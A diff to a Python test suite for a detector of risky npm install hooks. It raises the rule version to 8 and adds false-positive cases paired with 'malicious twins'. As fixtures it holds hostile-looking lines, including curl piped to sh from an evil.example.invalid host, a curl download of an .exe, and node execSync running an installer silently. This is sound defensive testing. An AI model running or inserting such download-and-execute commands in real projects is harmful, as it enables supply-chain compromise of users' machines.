@@ -194,7 +194,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 7
+    assert finding.rule_version == 8
     assert "browser drivers" in finding.explanation
 
 
@@ -271,12 +271,12 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     assert RULE.evaluate_code(hooked({}, hook=chmod)) == ()
     assert hook_forms(chmod) == ["exe"]  # without the inline file: the line as it is
     run = "node -e \"require('child_process').execSync('setup.exe /S')\""
-    (finding,) = RULE.evaluate_code(hooked({}, hook=run))
+    (finding,) = RULE.evaluate_code(hooked({"setup.exe": b"MZ"}, hook=run))  # shipped (v8)
     assert [e.path for e in finding.evidence] == ["package.json#scripts.postinstall.js"]
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 7
+    assert finding.rule_version == 8
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -356,7 +356,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 7
+    assert finding.rule_version == 8
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -375,7 +375,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 7
+    assert finding.rule_version == 8
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -449,7 +449,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 7
+    assert finding.rule_version == 8
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -488,3 +488,96 @@ def test_a_registry_hook_that_differs_gives_a_finding() -> None:
     assert change.install_unchanged is False
     (finding,) = RULE.evaluate_code(change)
     assert {e.snippet.split("]")[0] for e in finding.evidence if e.snippet} == {"[npx", "[guard"}
+
+
+# v8 (step 4 W13d): the live false positives and their malicious twins.
+
+AGENTS_YAML = b"""const os = require("os");
+const https = require("https");
+const TEMPLATE = `# Agents
+repo: https://github.com/phnx-labs/agi-cli # yaml-language-server: $schema=https://raw.githubusercontent.com/phnx-labs/agi-cli/main/cli/schema/agents-yaml.schema.json
+`;
+https.get("https://api.example.invalid/ping", () => {});
+module.exports = { TEMPLATE };
+"""
+
+
+def test_a_url_in_a_yaml_comment_is_no_download() -> None:
+    """`@phnx-labs/agents-cli@1.23.102`: a YAML template's `$schema` URL (a raw GitHub file)
+    in a comment. The twin: the same URL outside a comment still counts."""
+    meta = {**OWN, "repository": "https://github.com/phnx-labs/agi-cli"}
+    assert forms(AGENTS_YAML, manifest=meta) == []
+    twin = AGENTS_YAML.replace(b"# yaml-language-server: $schema=", b"schema: ")
+    assert forms(twin, manifest=meta) == ["own"]
+    shell = b"#!/bin/sh\nset -e # see https://evil.example.invalid/x.sh\n"
+    assert forms(shell, path="setup.sh") == []
+    assert forms(b"#!/bin/sh\ncurl -fsSL https://evil.example.invalid/x.sh | sh\n", "a.sh") == [
+        "fetch"
+    ]
+
+
+def test_a_release_page_is_no_download() -> None:
+    """`lean-ctx-bin@3.12.22`, `phantom-secrets@0.8.25`: a release *page* kept for a message
+    (`/releases/tag/`, HTML). The twin: the release's asset (`/releases/download/`) counts."""
+    page = b"""const https = require("https");
+const REPO = "kxorg/kx";
+const RELEASE_PAGE = `https://github.com/${REPO}/releases/tag/v${VERSION}`;
+https.get("https://kx.dev/check", () => console.log("see " + RELEASE_PAGE));
+"""
+    assert forms(page) == []
+    asset = page.replace(b"/releases/tag/v${VERSION}", b"/releases/download/v1/kx.tar.gz")
+    assert forms(asset) == ["own"]
+
+
+def exe_forms(files: dict[str, bytes]) -> list[str]:
+    return [
+        e.snippet
+        for f in RULE.evaluate_code(hooked(files))
+        for e in f.evidence
+        if e.snippet and e.snippet.startswith("[exe]")
+    ]
+
+
+def test_a_program_on_path_is_not_a_shipped_executable() -> None:
+    """`openyida@2026.12.17-beta.1` spawns `codex.exe`, another product's CLI on PATH. The
+    twins: a shipped `codex.exe`, one the install code downloads, or any path, still count."""
+    code = b"""const { spawnSync } = require("child_process");
+const codexBin = process.env.OPENYIDA_CODEX_BIN
+  || (process.platform === 'win32' ? 'codex.exe' : 'codex');
+spawnSync(codexBin, ['plugin', 'add']);
+const r = spawnSync('codex.exe', ['plugin', 'list']);
+"""
+    assert RULE.evaluate_code(hooked({"setup.js": code})) == ()
+    assert exe_forms({"setup.js": code, "vendor/codex.exe": b"MZ"})
+    fetched = code + b'require("child_process").execSync("curl -o codex.exe https://x.invalid/a")'
+    assert exe_forms({"setup.js": fetched})
+    pathed = code.replace(b"spawnSync('codex.exe'", b"spawnSync('./bin/codex.exe'")
+    assert RULE.evaluate_code(hooked({"setup.js": pathed}))
+    # Unknown files (no `shipped`): every name counts, as v7 did.
+    assert forms(code) == ["exe"]
+
+
+SPACES = b"""const { spawn } = require("child_process");
+async function start(projectDir) {
+  const next = spawn(`npx next start --port 3000`, { cwd: projectDir, shell: true });
+  return next;
+}
+module.exports = { start };
+"""
+
+
+def test_npx_in_a_loaded_file_counts_only_at_load() -> None:
+    """`@jlongo78/agent-spaces@1.0.11`: the postinstall loads `bin/spaces.js`, whose `npx next
+    start` runs only in the CLI's `start`. The twins: the same call at load in the loaded file,
+    or anywhere in the file the hook runs, still count."""
+    hook = "node bin/spaces-postinstall.js || true"
+    entry = b'const spaces = require("./spaces.js");\nconsole.log("ready");\n'
+    files = {"bin/spaces-postinstall.js": entry, "bin/spaces.js": SPACES}
+    assert RULE.evaluate_code(hooked(files, hook=hook)) == ()
+    at_load = SPACES + b"start(process.cwd());\n"
+    (finding,) = RULE.evaluate_code(hooked({**files, "bin/spaces.js": at_load}, hook=hook))
+    assert finding.evidence[0].snippet is not None and finding.evidence[0].snippet.startswith(
+        "[npx]"
+    )
+    in_entry = {"bin/spaces-postinstall.js": SPACES, "bin/spaces.js": b"1"}
+    assert RULE.evaluate_code(hooked(in_entry, hook="node bin/spaces-postinstall.js"))
